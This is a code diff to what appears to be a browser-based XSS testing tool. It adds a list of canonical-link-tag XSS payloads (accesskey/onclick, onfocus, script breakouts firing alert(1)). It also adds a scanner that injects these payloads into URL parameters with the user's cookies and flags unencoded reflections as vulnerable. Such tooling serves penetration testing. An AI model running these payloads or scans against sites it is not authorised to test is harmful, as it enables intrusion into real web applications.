@@ -230,6 +230,28 @@ const PAYLOADS = {
     ]
   },
   
+  canonical: {
+    name: 'Canonical Link Tag',
+    description: 'Payloads for XSS in canonical link tag href attribute',
+    payloads: [
+      "?'accesskey='x'onclick='alert(1)",
+      "?%27accesskey=%27x%27onclick=%27alert(1)",
+      "/?'accesskey='x'onclick='alert(1)",
+      "/?%27accesskey=%27x%27onclick=%27alert(1)",
+      "?'-alert(1)-'accesskey='x'onclick='alert(1)",
+      "?a]accesskey=x%20onclick=alert(1)",
+      "?a=1'accesskey='x'onclick='alert(1)",
+      "?a=1%27accesskey=%27x%27onclick=%27alert(1)",
+      "?'>alert(1)</script>",
+      "?%27%3Ealert(1)%3C/script%3E",
+      "?/><script>alert(1)</script>",
+      "?'onmouseover='alert(1)",
+      "?'onfocus='alert(1)'autofocus='",
+      "?'tabindex='1'onfocus='alert(1)'autofocus='",
+      "?a=b&c='accesskey='x'onclick='alert(1)"
+    ]
+  },
+  
   stored: {
     name: 'Stored XSS',
     description: 'Payloads specifically for stored XSS scenarios',
@@ -386,6 +408,17 @@ const CONTEXT_SUGGESTIONS = {
       '{{constructor.constructor("alert(1)")()}}',
       '{{$on.constructor("alert(1)")()}}'
     ]
+  },
+  canonical: {
+    name: 'Canonical Link Tag',
+    description: 'Input reflects in <link rel="canonical"> href attribute',
+    payloadCategories: ['canonical'],
+    specificPayloads: [
+      "?'accesskey='x'onclick='alert(1)",
+      "?%27accesskey=%27x%27onclick=%27alert(1)",
+      "/?'accesskey='x'onclick='alert(1)",
+      "?a=1'accesskey='x'onclick='alert(1)"
+    ]
   }
 };
 
@@ -441,6 +474,27 @@ function setupEventListeners() {
   document.getElementById('startUrlScanBtn').addEventListener('click', startUrlScan);
   document.getElementById('clearUrlResultsBtn').addEventListener('click', clearUrlResults);
   document.getElementById('scanUrl').addEventListener('input', e => parseUrlParams(e.target.value));
+  
+  // Payload category selector for URL scanning
+  document.querySelectorAll('#urlPayloadSelector .cat-btn').forEach(btn => {
+    btn.addEventListener('click', () => {
+      btn.classList.toggle('selected');
+      updateSelectedPayloadCount();
+    });
+  });
+  
+  document.getElementById('selectAllPayloadsBtn').addEventListener('click', () => {
+    document.querySelectorAll('#urlPayloadSelector .cat-btn').forEach(btn => btn.classList.add('selected'));
+    updateSelectedPayloadCount();
+  });
+  
+  document.getElementById('deselectAllPayloadsBtn').addEventListener('click', () => {
+    document.querySelectorAll('#urlPayloadSelector .cat-btn').forEach(btn => btn.classList.remove('selected'));
+    updateSelectedPayloadCount();
+  });
+  
+  // Initialize payload count
+  updateSelectedPayloadCount();
   
   // Response Interpreter
   document.getElementById('interpretBtn').addEventListener('click', interpretResponse);
@@ -1087,6 +1141,36 @@ async function autoFillForms() {
 }
 
 // ============ URL SCANNER ============
+function updateSelectedPayloadCount() {
+  const selectedCategories = document.querySelectorAll('#urlPayloadSelector .cat-btn.selected');
+  let totalPayloads = 0;
+  
+  selectedCategories.forEach(btn => {
+    const cat = btn.dataset.cat;
+    if (PAYLOADS[cat]) {
+      totalPayloads += PAYLOADS[cat].payloads.length;
+    }
+  });
+  
+  document.getElementById('selectedPayloadCount').textContent = totalPayloads;
+}
+
+function getSelectedPayloads() {
+  const selectedCategories = document.querySelectorAll('#urlPayloadSelector .cat-btn.selected');
+  const payloads = [];
+  
+  selectedCategories.forEach(btn => {
+    const cat = btn.dataset.cat;
+    if (PAYLOADS[cat]) {
+      PAYLOADS[cat].payloads.forEach(p => {
+        payloads.push({ payload: p, category: cat });
+      });
+    }
+  });
+  
+  return payloads;
+}
+
 function parseUrlParams(url) {
   const container = document.getElementById('detectedParams');
   
@@ -1132,9 +1216,16 @@ async function startUrlScan() {
     return;
   }
   
+  const selectedPayloads = getSelectedPayloads();
+  if (selectedPayloads.length === 0) {
+    log('error', 'Select at least one payload category to test');
+    return;
+  }
+  
   log('info', '═══════════════════════════════════════════');
   log('info', '       URL PARAMETER SCAN');
   log('info', '═══════════════════════════════════════════');
+  log('info', `Testing ${selectedPayloads.length} payloads against URL parameters`);
   
   const progress = document.getElementById('urlScanProgress');
   const progressFill = document.getElementById('urlProgressFill');
@@ -1146,44 +1237,164 @@ async function startUrlScan() {
   try {
     const urlObj = new URL(url);
     const params = [...urlObj.searchParams.entries()];
-    const hash = urlObj.hash;
-    
     const scanHash = document.getElementById('scanHash').checked;
-    const totalTests = params.length + (scanHash ? 1 : 0);
-    let completed = 0;
+    const scanCanonical = document.getElementById('scanCanonical').checked;
     
-    // Test each parameter
+    // First, test with marker to find which params reflect
+    log('info', '--- Phase 1: Finding reflective parameters ---');
+    const reflectiveParams = [];
+    
     for (const [key, value] of params) {
-      progressText.textContent = `Testing parameter: ${key}`;
-      log('info', `Testing parameter: ${key}`);
-      
+      progressText.textContent = `Checking if ${key} reflects...`;
       const testUrl = new URL(url);
       testUrl.searchParams.set(key, marker);
       
-      const result = await testUrlReflection(testUrl.href, marker, key, 'parameter');
-      if (result) results.push(result);
+      try {
+        const response = await fetch(testUrl.href, { credentials: 'include' });
+        const html = await response.text();
+        
+        if (html.includes(marker)) {
+          log('success', `  ✓ Parameter "${key}" reflects in response!`);
+          const context = analyzeReflectionContext(html, html.indexOf(marker), marker);
+          reflectiveParams.push({ key, context, html });
+          
+          // Check for canonical link
+          if (scanCanonical) {
+            const canonicalMatch = html.match(/<link[^>]*rel=["']?canonical["']?[^>]*>/i);
+            if (canonicalMatch && canonicalMatch[0].includes(marker)) {
+              log('warning', `  ⚠ Reflected in CANONICAL LINK tag!`);
+              context.isCanonical = true;
+              context.suggestions.push('canonical');
+            }
+          }
+        } else {
+          log('info', `  ✗ Parameter "${key}" does not reflect`);
+        }
+      } catch (e) {
+        log('warning', `  Could not test ${key}: ${e.message}`);
+      }
       
-      completed++;
-      progressFill.style.width = `${(completed / totalTests) * 100}%`;
-      
-      await delay(100);
+      await delay(50);
     }
     
-    // Test hash
+    // Test hash if enabled
     if (scanHash) {
-      progressText.textContent = 'Testing hash fragment';
-      log('info', 'Testing hash fragment');
+      progressText.textContent = 'Checking hash fragment...';
       const testUrl = url.split('#')[0] + '#' + marker;
-      const result = await testUrlReflection(testUrl, marker, 'hash', 'hash');
-      if (result) results.push(result);
+      try {
+        const response = await fetch(testUrl, { credentials: 'include' });
+        const html = await response.text();
+        if (html.includes(marker)) {
+          log('success', '  ✓ Hash fragment reflects!');
+          const context = analyzeReflectionContext(html, html.indexOf(marker), marker);
+          reflectiveParams.push({ key: '#hash', context, html, isHash: true });
+        }
+      } catch (e) {}
+    }
+    
+    if (reflectiveParams.length === 0) {
+      log('warning', 'No reflective parameters found.');
+      displayUrlResults([]);
+      progress.style.display = 'none';
+      return;
+    }
+    
+    // Phase 2: Test payloads against reflective parameters
+    log('info', '');
+    log('info', '--- Phase 2: Testing payloads ---');
+    
+    let totalTests = reflectiveParams.length * selectedPayloads.length;
+    let completed = 0;
+    
+    for (const param of reflectiveParams) {
+      log('info', `Testing payloads on parameter: ${param.key}`);
+      
+      for (const { payload, category } of selectedPayloads) {
+        completed++;
+        progressFill.style.width = `${(completed / totalTests) * 100}%`;
+        progressText.textContent = `Testing ${param.key}: ${payload.substring(0, 30)}...`;
+        
+        try {
+          const testUrl = new URL(url);
+          
+          if (param.isHash) {
+            // Can't really test hash via fetch, note this
+            continue;
+          }
+          
+          testUrl.searchParams.set(param.key, payload);
+          
+          const response = await fetch(testUrl.href, { credentials: 'include' });
+          const html = await response.text();
+          
+          // Check if payload is reflected without encoding
+          const payloadReflected = html.includes(payload);
+          
+          // Check for specific dangerous patterns
+          const dangerousPatterns = [
+            { pattern: /<script[^>]*>[^<]*alert\s*\(/i, name: 'Script execution' },
+            { pattern: /on\w+\s*=\s*["']?[^"']*alert\s*\(/i, name: 'Event handler' },
+            { pattern: /javascript\s*:/i, name: 'JavaScript protocol' },
+            { pattern: /<img[^>]*onerror\s*=/i, name: 'IMG onerror' },
+            { pattern: /<svg[^>]*onload\s*=/i, name: 'SVG onload' },
+            { pattern: /accesskey\s*=.*onclick\s*=/i, name: 'Accesskey XSS' }
+          ];
+          
+          let vulnType = null;
+          for (const { pattern, name } of dangerousPatterns) {
+            if (pattern.test(html) && payloadReflected) {
+              vulnType = name;
+              break;
+            }
+          }
+          
+          if (payloadReflected || vulnType) {
+            log('success', `  ✓ VULNERABLE! Payload reflected: ${payload.substring(0, 50)}`);
+            
+            const result = {
+              paramName: param.key,
+              paramType: param.isHash ? 'hash' : 'parameter',
+              payload,
+              category,
+              testUrl: testUrl.href,
+              reflected: payloadReflected,
+              vulnType,
+              context: analyzeReflectionContext(html, html.indexOf(payload) || 0, payload),
+              isCanonical: param.context.isCanonical
+            };
+            
+            results.push(result);
+            
+            // Add to findings
+            addFinding({
+              type: 'url_xss',
+              xssType: vulnType || 'Reflected XSS',
+              paramName: param.key,
+              payload,
+              url: testUrl.href,
+              context: result.context,
+              severity: vulnType ? 'critical' : 'high',
+              timestamp: Date.now()
+            });
+          }
+        } catch (e) {
+          // Silently continue
+        }
+        
+        // Small delay to avoid rate limiting
+        if (completed % 10 === 0) {
+          await delay(100);
+        }
+      }
     }
     
     displayUrlResults(results);
     
     if (results.length > 0) {
-      log('success', `✓ URL scan complete: ${results.length} reflection(s) found!`);
+      log('success', `✓ URL scan complete: ${results.length} vulnerability/ies found!`);
     } else {
-      log('info', 'URL scan complete: No reflections found');
+      log('info', 'URL scan complete: Parameters reflect but no unencoded payloads found.');
+      log('info', 'The application may be encoding special characters.');
     }
     
   } catch (e) {
@@ -1244,48 +1455,59 @@ function displayUrlResults(results) {
   if (results.length === 0) {
     container.innerHTML = `
       <div class="empty-state">
-        <div class="empty-icon">✅</div>
-        <h3>No Reflections Found</h3>
-        <p>The marker was not reflected in any URL parameter</p>
+        <div class="empty-icon">🔍</div>
+        <h3>No Vulnerabilities Found</h3>
+        <p>No unencoded payload reflections detected in URL parameters.</p>
+        <p style="margin-top:10px;font-size:12px;color:var(--text-dim);">
+          Try using the Snapshot Analyzer for stored XSS or different payload categories.
+        </p>
       </div>`;
     return;
   }
   
   container.innerHTML = results.map(r => `
-    <div class="url-result-card">
+    <div class="url-result-card ${r.vulnType ? 'vuln-confirmed' : ''}">
       <div class="result-header">
+        <span class="severity-badge ${r.vulnType ? 'critical' : 'high'}">${r.vulnType ? 'VULNERABLE' : 'REFLECTED'}</span>
         <span class="param-badge ${r.paramType}">${r.paramType}</span>
         <span class="param-name">${escapeHtml(r.paramName)}</span>
-        <span class="reflection-type type-${r.context.type}">${r.context.type}</span>
+        ${r.isCanonical ? '<span class="reflection-type type-canonical">CANONICAL</span>' : ''}
+        ${r.vulnType ? `<span class="vuln-type">${r.vulnType}</span>` : ''}
       </div>
       
       <div class="result-body">
         <div class="result-row">
-          <label>Test URL:</label>
-          <a href="${escapeAttr(r.testUrl)}" target="_blank" class="test-url">${escapeHtml(r.testUrl)}</a>
+          <label>Category:</label>
+          <span class="payload-category-tag">${r.category}</span>
         </div>
         
         <div class="result-row">
-          <label>Context:</label>
-          <span>${getContextDescription(r.context)}</span>
-        </div>
-        
-        <div class="result-row">
-          <label>Snippet:</label>
-          <pre class="code-snippet">${highlightMarker(escapeHtml(r.context.snippet), r.context.marker)}</pre>
-        </div>
-        
-        <div class="result-row">
-          <label>Suggested Payloads:</label>
-          <div class="suggested-payloads">
-            ${getSuggestedPayloads(r.context).slice(0, 5).map(p => `
-              <div class="suggested-payload" onclick="copyPayload(this)" data-payload="${escapeAttr(p)}">
-                <code>${escapeHtml(p)}</code>
-                <button class="copy-btn">Copy</button>
-              </div>
-            `).join('')}
+          <label>Payload:</label>
+          <div class="payload-display">
+            <code>${escapeHtml(r.payload)}</code>
+            <button class="copy-btn" onclick="copyPayload(this); event.stopPropagation();" data-payload="${escapeAttr(r.payload)}">Copy</button>
           </div>
         </div>
+        
+        <div class="result-row">
+          <label>Test URL (click to verify):</label>
+          <a href="${escapeAttr(r.testUrl)}" target="_blank" class="test-url">${escapeHtml(r.testUrl.substring(0, 100))}${r.testUrl.length > 100 ? '...' : ''}</a>
+        </div>
+        
+        ${r.context?.snippet ? `
+        <div class="result-row">
+          <label>Context:</label>
+          <pre class="code-snippet">${highlightMarker(escapeHtml(r.context.snippet), r.payload)}</pre>
+        </div>
+        ` : ''}
+        
+        ${r.isCanonical ? `
+        <div class="result-row important-note">
+          <label>⚠️ Canonical Link XSS</label>
+          <p>This payload reflects in a &lt;link rel="canonical"&gt; tag.</p>
+          <p>Try: <code>?'accesskey='x'onclick='alert(1)</code></p>
+        </div>
+        ` : ''}
       </div>
     </div>
   `).join('');
